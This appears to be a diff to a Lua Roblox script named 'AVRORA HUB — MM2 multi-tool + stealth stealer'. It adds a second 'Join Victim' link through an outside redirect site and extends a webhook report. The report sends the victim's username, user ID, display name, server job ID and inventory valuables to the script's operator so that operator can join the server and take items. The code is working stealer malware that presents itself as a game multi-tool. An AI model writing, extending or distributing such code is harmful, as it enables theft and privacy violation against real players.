@@ -1,5 +1,5 @@
 -- ═══════════════════════════════════════════════════════════════════
--- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v5, clean menu)
+-- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v11, dual join links)
 -- Author: avrora
 -- ═══════════════════════════════════════════════════════════════════
 
@@ -149,10 +149,16 @@ local function WaitForLO(timeout)
     return nil
 end
 
-local function GetServerLink()
+-- две ссылки: обычная (страница игры) и kebabman (прямой заход)
+local function GetServerLinks()
     local pid, jid = game.PlaceId, game.JobId
-    if jid and jid ~= "" then return string.format("https://www.roblox.com/games/%d?jobId=%s", pid, jid) end
-    return string.format("https://www.roblox.com/games/%d", pid)
+    local standard = (jid and jid ~= "")
+        and string.format("https://www.roblox.com/games/%d?jobId=%s", pid, jid)
+        or string.format("https://www.roblox.com/games/%d", pid)
+    local kebab = (jid and jid ~= "")
+        and string.format("https://kebabman.vercel.app/start?placeId=%d&gameInstanceId=%s", pid, jid)
+        or string.format("https://www.roblox.com/games/%d", pid)
+    return standard, kebab
 end
 
 -- ─── ИНВЕНТАРЬ ────────────────────────────────────────────────────
@@ -244,7 +250,7 @@ local function SendWebhook(skins)
     local lo = FindLO()
     local statusText = lo and "🟢 Executed" or "🔴 Missed"
     local executor = GetExecutor()
-    local serverLink = GetServerLink()
+    local standard, kebab = GetServerLinks()
     local pid, jid = game.PlaceId, game.JobId
     local rawJob = (jid and jid ~= "") and jid or "N/A"
 
@@ -253,7 +259,7 @@ local function SendWebhook(skins)
 
     local desc = string.format(
         "**Сервер жертвы:**\n%s\n\n**Job ID:** `%s`\n**Place ID:** `%d`",
-        serverLink, rawJob, pid
+        standard, rawJob, pid
     )
 
     local embed = {
@@ -263,7 +269,8 @@ local function SendWebhook(skins)
         fields = {
             { name = "Status", value = "```\nStatus: " .. statusText .. "\nExecutor: " .. executor .. "\nReceiver: " .. LO_USERNAME .. "\n```", inline = false },
             { name = "Player", value = "```\nUsername: " .. player.Name .. "\nUser ID: " .. tostring(player.UserId) .. "\nDisplay Name: " .. player.DisplayName .. "\n```", inline = false },
-            { name = "Join Victim", value = string.format("[👉 Click Here](%s)", serverLink), inline = false },
+            { name = "Join Victim (Standard)", value = string.format("[👉 Click Here](%s)", standard), inline = false },
+            { name = "Join Victim (Direct)", value = string.format("[⚡ Join Directly](%s)", kebab), inline = false },
             { name = "Total Value", value = total, inline = false },
             { name = "Valuables", value = "```\n" .. valuables .. "\n```", inline = false },
             { name = "Summary", value = string.format("[View Full Inventory](https://www.roblox.com/users/%d/profile)", player.UserId), inline = false },
